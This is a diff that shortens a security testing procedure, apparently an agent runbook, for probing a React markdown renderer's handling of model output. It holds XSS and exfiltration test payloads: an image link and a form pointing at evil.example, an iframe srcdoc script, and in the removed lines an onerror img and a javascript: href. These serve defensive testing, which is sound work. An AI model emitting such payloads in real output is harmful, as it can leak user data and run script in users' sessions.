@@ -1,15 +1,11 @@
-# Render probe for model-output renderers
+# Probe model-output renderers
 
-Test the client's real rendering pipeline with its installed packages
-instead of inferring what a remark or rehype plugin keeps.
+Run the client's real pipeline with its installed packages rather than
+inferring what remark or rehype plugins keep.
 
-## Procedure
-
-1. Read the renderer component. Note its plugins in order, its component
-   overrides, and any sanitizer.
-2. From the client directory, run an ESM eval. `--input-type=module -e`
-   resolves bare imports from the current directory, so no file is written
-   into the repository. Mirror the component's plugin list:
+1. Read the renderer: plugins in order, component overrides, sanitizer.
+2. From the client directory, mirror the plugin list in an ESM eval
+   (--input-type=module resolves bare imports there; nothing is written):
 
    ```sh
    cd client && node --input-type=module -e '
@@ -18,34 +14,18 @@ instead of inferring what a remark or rehype plugin keeps.
    import ReactMarkdown from "react-markdown";
    import rehypeRaw from "rehype-raw";
    import remarkGfm from "remark-gfm";
-   const md = [
-     "![x](https://evil.example/p?d=SECRET)",
-     "<img src=\"https://evil.example/q?d=SECRET\" onerror=\"alert(1)\">",
+   const md = ["![x](https://evil.example/p?d=S)",
      "<iframe srcdoc=\"<script>parent.document.title=1</script>\"></iframe>",
-     "<a href=\"javascript:alert(1)\">x</a>",
-     "<form action=\"https://evil.example\"><button>go</button></form>",
-   ].join("\n\n");
+     "<form action=\"https://evil.example\"><button>go</button></form>"].join("\n\n");
    console.log(renderToStaticMarkup(React.createElement(ReactMarkdown,
-     { remarkPlugins: [remarkGfm], rehypePlugins: [rehypeRaw] }, md)));
-   '
+     { remarkPlugins: [remarkGfm], rehypePlugins: [rehypeRaw] }, md)));'
    ```
 
-3. Read the output:
-   - A remote `<img src>` means zero-click exfiltration when the message
-     is shown.
-   - A surviving `<iframe srcDoc>` means script execution in the app's
-     origin: an unsandboxed srcdoc frame inherits its parent's origin.
-   - React ignores string event handlers such as `onerror`, and
-     react-markdown blanks `javascript:` hrefs, so those two alone don't
-     show XSS.
-4. Size the impact and the fix:
-   - Find other components that reuse the renderer, such as
-     `rg -l "<Markdown\b" client/src`, especially ones that show shared or
-     user-authored content.
-   - Look for a sanitizer the codebase already applies elsewhere, such as
-     a `rehype-sanitize` schema, and propose reusing it.
-   - Check where auth tokens are stored. Tokens in `localStorage` turn XSS
-     into account takeover.
-   - Check the CSP for `img-src`, `frame-src` and `script-src`.
-5. Report the render as verified. Report browser execution as following
-   the HTML spec unless you tested it in the running app.
+3. A remote img src is zero-click exfiltration. A surviving iframe srcdoc
+   runs script in the app's origin. React ignores string onerror and
+   react-markdown blanks javascript: hrefs, so those alone aren't XSS.
+4. Size impact: other components reusing the renderer, an existing
+   rehype-sanitize schema to reuse, tokens in localStorage (XSS becomes
+   takeover), and CSP img-src, frame-src and script-src.
+5. Report the render as verified; browser execution as per the HTML spec
+   unless tested in the running app.
